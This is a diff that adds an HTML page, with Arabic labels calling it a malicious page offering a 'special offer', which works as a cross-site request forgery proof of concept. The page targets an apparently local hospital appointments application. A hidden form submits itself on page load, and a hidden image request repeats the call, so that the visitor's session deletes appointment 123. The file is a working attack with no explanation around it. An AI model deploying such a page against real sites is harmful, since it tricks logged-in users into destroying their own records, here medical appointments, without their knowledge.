@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>صفحة ضارة</title>
+</head>
+<body>
+    <h1>عرض خاص! اضغط هنا</h1>
+    
+    <!-- نموذج خفي يقوم بحذف موعد -->
+    <form id="csrfForm" method="POST" action="http://localhost/hospital/appointments.php" style="display:none;">
+        <input type="hidden" name="delete_appointment" value="1">
+        <input type="hidden" name="appointment_id" value="123">
+    </form>
+    
+    <script>
+        // إرسال النموذج تلقائياً عند زيارة الصفحة
+        document.getElementById('csrfForm').submit();
+    </script>
+    
+    <img src="http://localhost/hospital/appointments.php?delete_appointment=1&appointment_id=123" style="display:none;">
+</body>
+</html>
